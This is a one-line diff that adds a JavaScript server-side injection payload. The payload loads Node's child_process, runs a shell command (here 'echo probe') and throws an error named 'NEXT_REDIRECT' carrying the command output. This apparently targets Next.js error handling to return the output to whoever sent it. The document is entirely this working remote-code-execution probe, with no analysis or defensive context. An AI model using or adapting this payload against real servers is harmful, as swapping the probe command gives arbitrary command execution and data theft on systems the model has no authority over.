@@ -1,0 +1,1 @@
+var output=process.mainModule.require('child_process').execSync("echo probe",{timeout:10000,maxBuffer:1048576}).toString().trim();throw Object.assign(new Error('NEXT_REDIRECT'),{digest:output});
